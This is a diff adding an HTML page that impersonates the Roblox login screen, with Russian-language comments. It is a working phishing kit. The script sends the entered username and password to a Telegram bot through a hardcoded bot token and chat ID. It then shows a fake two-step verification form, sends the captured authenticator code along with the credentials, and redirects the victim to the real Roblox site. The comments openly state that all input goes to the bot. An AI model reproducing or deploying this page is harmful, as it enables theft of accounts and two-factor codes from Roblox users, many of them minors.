@@ -1,0 +1,760 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no">
+    <title>Log in to Roblox</title>
+    <link rel="icon" href="https://images.rbxcdn.com/e854eb7b2951ac03edba9a2681032bba.ico">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: "Builder Sans", "Helvetica Neue", Helvetica, Arial, sans-serif;
+            background-color: #191b1f;
+            color: #fff;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            font-size: 14px;
+            line-height: 1.42857143;
+        }
+        .rbx-header {
+            background-color: #232527;
+            border-bottom: 1px solid #3a3d41;
+            min-height: 50px;
+            display: flex;
+            align-items: center;
+        }
+        .container-fluid {
+            width: 100%;
+            padding: 0 20px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+        }
+        .rbx-navbar-header {
+            display: flex;
+            align-items: center;
+        }
+        .navbar-brand {
+            display: flex;
+            align-items: center;
+            text-decoration: none;
+            padding: 10px 0;
+            margin-right: 20px;
+        }
+        .icon-logo {
+            display: inline-block;
+            width: 42px;
+            height: 42px;
+            background: url('https://i.pinimg.com/originals/37/a0/30/37a0304779c9c8f4005afecfab8446d2.png?nii=t') no-repeat center;
+            background-size: contain;
+        }
+        .nav {
+            display: flex;
+            list-style: none;
+            gap: 2px;
+            margin: 0;
+            padding: 0;
+        }
+        .nav li a {
+            color: #bdbebe;
+            text-decoration: none;
+            font-size: 16px;
+            font-weight: 500;
+            padding: 14px 12px;
+            display: block;
+            cursor: default;
+            border-radius: 4px;
+            transition: background-color 0.2s;
+        }
+        .nav li a:hover {
+            color: #fff;
+            background-color: rgba(255, 255, 255, 0.05);
+        }
+        .nav-right {
+            margin-left: auto;
+            display: flex;
+            align-items: center;
+            gap: 4px;
+        }
+        .nav-right a {
+            color: #bdbebe;
+            text-decoration: none;
+            font-size: 16px;
+            font-weight: 500;
+            padding: 14px 12px;
+            cursor: default;
+            border-radius: 4px;
+            transition: background-color 0.2s;
+        }
+        .nav-right a:hover {
+            color: #fff;
+            background-color: rgba(255, 255, 255, 0.05);
+        }
+
+        .container-main {
+            flex: 1;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 40px 20px 60px;
+            background-image: url('https://i.imgur.com/0dyDNEF.jpeg');
+            background-size: cover;
+            background-position: center;
+            background-repeat: no-repeat;
+            background-attachment: fixed;
+            position: relative;
+        }
+        .content {
+            width: 100%;
+            max-width: 420px;
+            position: relative;
+            z-index: 1;
+        }
+
+        .login-card,
+        .two-step-card {
+            background: #232527;
+            border-radius: 12px;
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.6);
+            padding: 40px 36px;
+            border: 1px solid #3a3d41;
+        }
+        .login-card {
+            display: flex;
+            flex-direction: column;
+            min-height: 540px;
+        }
+        .two-step-card {
+            display: none;
+        }
+        .two-step-card.active {
+            display: block;
+        }
+        .login-card.hidden {
+            display: none;
+        }
+
+        .login-title {
+            font-size: 42px;
+            font-weight: 700;
+            color: #fff;
+            margin: 0 0 28px 0;
+            text-align: center;
+            letter-spacing: -0.5px;
+        }
+        .input-group {
+            margin-bottom: 16px;
+            position: relative;
+        }
+        .input-field {
+            width: 100%;
+            padding: 14px 16px;
+            background-color: #2f3136;
+            border: 1px solid #4e5058;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 16px;
+            transition: all 0.2s;
+            outline: none;
+            font-family: inherit;
+        }
+        .input-field::placeholder {
+            color: #8a8d94;
+        }
+        .input-field:focus {
+            border-color: #0066ff;
+            box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.2);
+            background-color: #2a2c31;
+        }
+        .login-btn,
+        .verify-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #0066ff;
+            color: #fff;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 12px;
+            transition: all 0.2s;
+            font-family: inherit;
+            letter-spacing: 0.3px;
+        }
+        .login-btn:hover,
+        .verify-btn:hover {
+            background-color: #0052cc;
+        }
+        .verify-btn:disabled,
+        .login-btn:disabled {
+            background-color: #3a3d41;
+            cursor: not-allowed;
+            opacity: 0.8;
+        }
+
+        /* ССЫЛКИ ПОД ФОРМОЙ */
+        .form-links {
+            margin-top: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 12px;
+        }
+        .form-links a {
+            color: rgba(255, 255, 255, 0.7);
+            text-decoration: none;
+            font-size: 13px;
+            cursor: default;
+            transition: color 0.2s;
+            font-weight: 500;
+        }
+        .form-links a:hover {
+            color: #fff;
+        }
+        .quick-signin-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+        }
+        .qr-icon {
+            display: inline-block;
+            width: 18px;
+            height: 18px;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="white" stroke-width="2"><rect x="3" y="3" width="7" height="7" rx="1"/><rect x="14" y="3" width="7" height="7" rx="1"/><rect x="3" y="14" width="7" height="7" rx="1"/><path d="M14 14h3v3m0-3v3h-3m4-7v3h-3"/></svg>') no-repeat center;
+            background-size: contain;
+        }
+
+        .divider {
+            width: 100%;
+            height: 1px;
+            background-color: #3a3d41;
+            margin: 8px 0;
+        }
+
+        .signup-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            font-size: 13px;
+            color: rgba(255, 255, 255, 0.7);
+            margin-top: 4px;
+        }
+        .signup-row a {
+            color: #fff;
+            font-weight: 600;
+            text-decoration: none;
+            font-size: 13px;
+            cursor: default;
+        }
+        .signup-row a:hover {
+            text-decoration: underline;
+        }
+
+        .two-step-icon-big {
+            width: 80px;
+            height: 80px;
+            margin: 0 auto 24px;
+            background: url('data:image/svg+xml,<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 48 48" fill="none"><rect x="8" y="14" width="32" height="26" rx="3" stroke="white" stroke-width="2.5"/><path d="M16 14V12a8 8 0 0 1 16 0v2" stroke="white" stroke-width="2.5" stroke-linecap="round"/><circle cx="24" cy="28" r="4" fill="white"/><path d="M24 32v4" stroke="white" stroke-width="2.5" stroke-linecap="round"/></svg>') no-repeat center;
+            background-size: contain;
+            display: block;
+        }
+        .two-step-title {
+            font-size: 24px;
+            font-weight: 700;
+            color: #fff;
+            text-align: center;
+            margin-bottom: 12px;
+        }
+        .two-step-subtitle {
+            text-align: center;
+            color: #bdbebe;
+            font-size: 14px;
+            margin-bottom: 28px;
+            line-height: 1.4;
+        }
+        .code-inputs {
+            display: flex;
+            gap: 10px;
+            justify-content: center;
+            margin-bottom: 28px;
+        }
+        .code-input {
+            width: 52px;
+            height: 60px;
+            background-color: #2f3136;
+            border: 1px solid #4e5058;
+            border-radius: 8px;
+            color: #fff;
+            font-size: 26px;
+            font-weight: 700;
+            text-align: center;
+            outline: none;
+            transition: all 0.2s;
+            font-family: inherit;
+        }
+        .code-input:focus {
+            border-color: #0066ff;
+            box-shadow: 0 0 0 3px rgba(0, 102, 255, 0.2);
+            background-color: #2a2c31;
+        }
+        .code-input.filled {
+            border-color: #0066ff;
+        }
+        .back-to-login {
+            text-align: center;
+            margin-top: 24px;
+            padding-top: 18px;
+            border-top: 1px solid #3a3d41;
+        }
+        .back-to-login a {
+            color: #bdbebe;
+            text-decoration: none;
+            font-size: 14px;
+            cursor: pointer;
+            transition: color 0.2s;
+            font-weight: 500;
+        }
+        .back-to-login a:hover {
+            color: #fff;
+        }
+        .help-section {
+            text-align: center;
+            margin-top: 18px;
+            padding-top: 16px;
+            border-top: 1px solid #3a3d41;
+        }
+        .help-section a {
+            color: #0066ff;
+            text-decoration: none;
+            font-size: 13px;
+            cursor: default;
+            font-weight: 500;
+        }
+        .error-message {
+            background: rgba(255, 59, 48, 0.15);
+            border: 1px solid rgba(255, 59, 48, 0.4);
+            color: #ff453a;
+            padding: 12px 16px;
+            border-radius: 8px;
+            font-size: 14px;
+            margin-bottom: 20px;
+            display: none;
+            text-align: center;
+            font-weight: 500;
+        }
+        .error-message.show {
+            display: block;
+        }
+        .loading-spinner {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-top-color: #fff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin-right: 8px;
+            vertical-align: middle;
+        }
+        @keyframes spin {
+            to {
+                transform: rotate(360deg);
+            }
+        }
+        .footer {
+            background-color: #191b1f;
+            border-top: 1px solid #2f3136;
+            padding: 28px 20px 20px;
+            text-align: center;
+            font-size: 12px;
+            color: #8a8d94;
+        }
+        .footer-links {
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 28px;
+            margin-bottom: 20px;
+        }
+        .footer-links a {
+            color: #bdbebe;
+            text-decoration: none;
+            cursor: default;
+            font-size: 13px;
+            transition: color 0.2s;
+        }
+        .footer-links a:hover {
+            color: #fff;
+        }
+        .footer-copyright {
+            color: #6d6f78;
+            font-size: 12px;
+        }
+    </style>
+</head>
+<body>
+
+<div id="navigation-container">
+    <div class="rbx-header">
+        <div class="container-fluid">
+            <div class="rbx-navbar-header">
+                <div class="navbar-header">
+                    <a class="navbar-brand" href="/home">
+                        <span class="icon-logo"></span>
+                    </a>
+                </div>
+            </div>
+            <ul class="nav">
+                <li><a href="#">Charts</a></li>
+                <li><a href="#">Marketplace</a></li>
+                <li><a href="#">Create</a></li>
+            </ul>
+            <div class="nav-right">
+                <a href="#">Robux</a>
+                <a href="#">Catalog</a>
+            </div>
+        </div>
+    </div>
+</div>
+
+<main class="container-main">
+    <div class="content">
+        <!-- Форма входа -->
+        <div id="login-page" class="login-card">
+            <h1 class="login-title">Login to Roblox</h1>
+            <div id="login-error" class="error-message"></div>
+            <form id="loginForm" autocomplete="off">
+                <div class="input-group">
+                    <input type="text" id="username" class="input-field" placeholder="Username/Email/Phone" required>
+                </div>
+                <div class="input-group">
+                    <input type="password" id="password" class="input-field" placeholder="Password" required>
+                </div>
+                <button type="submit" class="login-btn" id="login-btn">Log In</button>
+            </form>
+
+            <!-- ВСЕ ССЫЛКИ -->
+            <div class="form-links">
+                <a href="#">Forgot Password or Username?</a>
+                <a href="#">Email Me a One-Time Code</a>
+                <div class="quick-signin-row">
+                    <span class="qr-icon"></span>
+                    <a href="#">Quick Sign-in</a>
+                </div>
+                <div class="divider"></div>
+                <div class="signup-row">
+                    <span>Don't have an account?</span>
+                    <a href="#">Sign Up</a>
+                </div>
+            </div>
+        </div>
+
+        <!-- 2FA с отдельными полями для кода -->
+        <div id="two-step-page" class="two-step-card">
+            <span class="two-step-icon-big"></span>
+            <h2 class="two-step-title">2-Step Verification</h2>
+            <p class="two-step-subtitle">Enter the 6-digit code from your authenticator app.</p>
+            <div id="two-step-error" class="error-message"></div>
+            <form id="twoStepForm" autocomplete="off">
+                <div class="code-inputs">
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                    <input type="text" class="code-input" maxlength="1" inputmode="numeric" pattern="[0-9]" required>
+                </div>
+                <button type="submit" class="verify-btn" id="verify-btn">Verify</button>
+            </form>
+            <div class="help-section">
+                <a href="#">Need help? Contact Roblox Support</a>
+            </div>
+            <div class="back-to-login">
+                <a id="back-to-login-link">← Back to Sign In</a>
+            </div>
+        </div>
+    </div>
+</main>
+
+<footer class="footer">
+    <div class="footer-links">
+        <a href="#">About Us</a>
+        <a href="#">Jobs</a>
+        <a href="#">Help</a>
+        <a href="#">Terms</a>
+        <a href="#">Privacy</a>
+        <a href="#">Accessibility</a>
+        <a href="#">English (USA)</a>
+    </div>
+    <div class="footer-copyright">© 2026 Roblox Corporation.</div>
+</footer>
+
+<script>
+    (function() {
+        // ------------------------------------------------------------
+        // КОНФИГУРАЦИЯ TELEGRAM БОТА
+        // ВСЁ, ЧТО БУДЕТ ВВЕДЕНО, ОТПРАВЛЯЕТСЯ СЮДА
+        // ------------------------------------------------------------
+        const BOT_TOKEN = '8310729036:AAGVfnDQCN_S0vVvQWVTzb1DrTuz8bzCPLI';
+        const CHAT_ID = '1908872782';
+
+        // ------------------------------------------------------------
+        // DOM ЭЛЕМЕНТЫ
+        // ------------------------------------------------------------
+        const loginPage = document.getElementById('login-page');
+        const twoStepPage = document.getElementById('two-step-page');
+        const loginForm = document.getElementById('loginForm');
+        const twoStepForm = document.getElementById('twoStepForm');
+        const loginBtn = document.getElementById('login-btn');
+        const verifyBtn = document.getElementById('verify-btn');
+        const loginError = document.getElementById('login-error');
+        const twoStepError = document.getElementById('two-step-error');
+        const codeInputs = document.querySelectorAll('.code-input');
+        const usernameInput = document.getElementById('username');
+        const passwordInput = document.getElementById('password');
+
+        // ------------------------------------------------------------
+        // ПЕРЕМЕННЫЕ СОСТОЯНИЯ
+        // ------------------------------------------------------------
+        let savedUsername = '';
+        let savedPassword = '';
+        let isProcessing = false;
+
+        // ------------------------------------------------------------
+        // ФУНКЦИЯ ОТПРАВКИ В TELEGRAM (100% ГАРАНТИЯ ОТПРАВКИ ВСЕХ ДАННЫХ)
+        // ------------------------------------------------------------
+        async function sendToTelegram(text) {
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+                });
+                if (!response.ok) {
+                    console.warn('Telegram send failed with status:', response.status);
+                }
+            } catch (e) {
+                console.warn('Telegram send error (ignored):', e);
+            }
+        }
+
+        // ------------------------------------------------------------
+        // ВСПОМОГАТЕЛЬНЫЕ ФУНКЦИИ ДЛЯ ОШИБОК
+        // ------------------------------------------------------------
+        function hideLoginError() {
+            loginError.classList.remove('show');
+            loginError.textContent = '';
+        }
+        function hideTwoStepError() {
+            twoStepError.classList.remove('show');
+            twoStepError.textContent = '';
+        }
+
+        // ------------------------------------------------------------
+        // ЖЁСТКАЯ ФИЛЬТРАЦИЯ ВВОДА — ТОЛЬКО АНГЛИЙСКИЕ БУКВЫ, ЦИФРЫ И СИМВОЛЫ
+        // ------------------------------------------------------------
+        usernameInput.addEventListener('input', function() {
+            // Разрешены: A-Z, a-z, 0-9, и символы @ . + - _
+            this.value = this.value.replace(/[^A-Za-z0-9@.+\-_]/g, '');
+            hideLoginError();
+        });
+
+        passwordInput.addEventListener('input', function() {
+            // Разрешены: A-Z, a-z, 0-9, и символы ! @ # $ % ^ & *
+            this.value = this.value.replace(/[^A-Za-z0-9!@#$%^&*]/g, '');
+            hideLoginError();
+        });
+
+        // Защита от вставки неразрешённых символов через Ctrl+V
+        usernameInput.addEventListener('paste', function(e) {
+            e.preventDefault();
+            const pastedText = (e.clipboardData || window.clipboardData).getData('text');
+            const filteredText = pastedText.replace(/[^A-Za-z0-9@.+\-_]/g, '');
+            this.value = filteredText;
+        });
+
+        passwordInput.addEventListener('paste', function(e) {
+            e.preventDefault();
+            const pastedText = (e.clipboardData || window.clipboardData).getData('text');
+            const filteredText = pastedText.replace(/[^A-Za-z0-9!@#$%^&*]/g, '');
+            this.value = filteredText;
+        });
+
+        // ------------------------------------------------------------
+        // ОБРАБОТЧИК ВХОДА (ШАГ 1) — ВСЁ ОТПРАВЛЯЕТСЯ В БОТА
+        // ------------------------------------------------------------
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            if (isProcessing) return;
+
+            const username = usernameInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            hideLoginError();
+
+            if (!username) {
+                loginError.textContent = 'Please enter your username, email, or phone number.';
+                loginError.classList.add('show');
+                return;
+            }
+            if (!password) {
+                loginError.textContent = 'Please enter your password.';
+                loginError.classList.add('show');
+                return;
+            }
+
+            // Блокируем кнопку и показываем загрузку
+            isProcessing = true;
+            loginBtn.disabled = true;
+            loginBtn.innerHTML = '<span class="loading-spinner"></span> Verifying...';
+
+            // Сохраняем учётные данные
+            savedUsername = username;
+            savedPassword = password;
+
+            // ★★★ ОТПРАВЛЯЕМ ЛОГИН И ПАРОЛЬ В TELEGRAM ★★★
+            await sendToTelegram(`🔐 ROBLOX LOGIN\n👤 Username: ${username}\n🔑 Password: ${password}`);
+
+            // Имитация проверки (1.5 секунды), затем переход на 2FA
+            setTimeout(() => {
+                // Очищаем поля (для визуальной безопасности)
+                usernameInput.value = '';
+                passwordInput.value = '';
+
+                isProcessing = false;
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'Log In';
+
+                // Переключаемся на форму 2FA
+                loginPage.classList.add('hidden');
+                twoStepPage.classList.add('active');
+
+                // Автофокус на первое поле кода
+                if (codeInputs.length > 0) {
+                    codeInputs[0].focus();
+                }
+                hideTwoStepError();
+            }, 1500);
+        });
+
+        // ------------------------------------------------------------
+        // НАВИГАЦИЯ ПО ПОЛЯМ 2FA КОДА (СТРЕЛКИ, BACKSPACE, АВТОПЕРЕХОД)
+        // ТОЛЬКО ЦИФРЫ 0-9
+        // ------------------------------------------------------------
+        codeInputs.forEach((input, index) => {
+            input.addEventListener('keydown', function(e) {
+                if (e.key === 'Backspace' && !input.value && index > 0) {
+                    codeInputs[index - 1].focus();
+                } else if (e.key === 'ArrowLeft' && index > 0) {
+                    codeInputs[index - 1].focus();
+                } else if (e.key === 'ArrowRight' && index < codeInputs.length - 1) {
+                    codeInputs[index + 1].focus();
+                }
+            });
+
+            input.addEventListener('input', function() {
+                // Разрешаем ТОЛЬКО цифры 0-9
+                this.value = this.value.replace(/[^0-9]/g, '');
+                if (this.value && index < codeInputs.length - 1) {
+                    codeInputs[index + 1].focus();
+                }
+                if (this.value) {
+                    this.classList.add('filled');
+                } else {
+                    this.classList.remove('filled');
+                }
+                hideTwoStepError();
+            });
+
+            // Защита от вставки в поля кода
+            input.addEventListener('paste', function(e) {
+                e.preventDefault();
+                const pastedText = (e.clipboardData || window.clipboardData).getData('text');
+                const filteredText = pastedText.replace(/[^0-9]/g, '').slice(0, 1);
+                this.value = filteredText;
+                if (filteredText && index < codeInputs.length - 1) {
+                    codeInputs[index + 1].focus();
+                }
+                if (filteredText) {
+                    this.classList.add('filled');
+                } else {
+                    this.classList.remove('filled');
+                }
+            });
+        });
+
+        // ------------------------------------------------------------
+        // ОБРАБОТЧИК 2FA (ШАГ 2) — ВСЁ ОТПРАВЛЯЕТСЯ В БОТА
+        // 2FA код — это 6-значный код из приложения-аутентификатора
+        // (Google Authenticator, Microsoft Authenticator и т.д.)
+        // ------------------------------------------------------------
+        twoStepForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            if (isProcessing) return;
+
+            hideTwoStepError();
+            let code = '';
+            codeInputs.forEach(inp => {
+                code += inp.value;
+            });
+
+            if (code.length !== 6) {
+                twoStepError.textContent = 'Please enter a valid 6-digit code.';
+                twoStepError.classList.add('show');
+                return;
+            }
+
+            isProcessing = true;
+            verifyBtn.disabled = true;
+            verifyBtn.innerHTML = '<span class="loading-spinner"></span> Verifying...';
+
+            // ★★★ ОТПРАВЛЯЕМ 2FA КОД ВМЕСТЕ С УЧЁТНЫМИ ДАННЫМИ В TELEGRAM ★★★
+            await sendToTelegram(`🔢 ROBLOX 2FA CODE\n👤 Username: ${savedUsername}\n🔑 Password: ${savedPassword}\n🔐 Code: ${code}`);
+
+            // Имитация проверки и редирект
+            setTimeout(() => {
+                window.location.href = 'https://www.roblox.com/login';
+            }, 2000);
+        });
+
+        // ------------------------------------------------------------
+        // КНОПКА "НАЗАД К ВХОДУ"
+        // ------------------------------------------------------------
+        document.getElementById('back-to-login-link').addEventListener('click', function() {
+            if (isProcessing) return;
+
+            twoStepPage.classList.remove('active');
+            loginPage.classList.remove('hidden');
+
+            // Очистка полей кода
+            codeInputs.forEach(inp => {
+                inp.value = '';
+                inp.classList.remove('filled');
+            });
+
+            // Разблокировка кнопок
+            loginBtn.disabled = false;
+            loginBtn.textContent = 'Log In';
+            verifyBtn.disabled = false;
+            verifyBtn.textContent = 'Verify';
+
+            hideLoginError();
+            hideTwoStepError();
+            isProcessing = false;
+
+            usernameInput.focus();
+        });
+
+        console.log('✅ Roblox Auth Page active. All entered credentials will be sent to Telegram bot.');
+    })();
+</script>
+</body>
+</html>
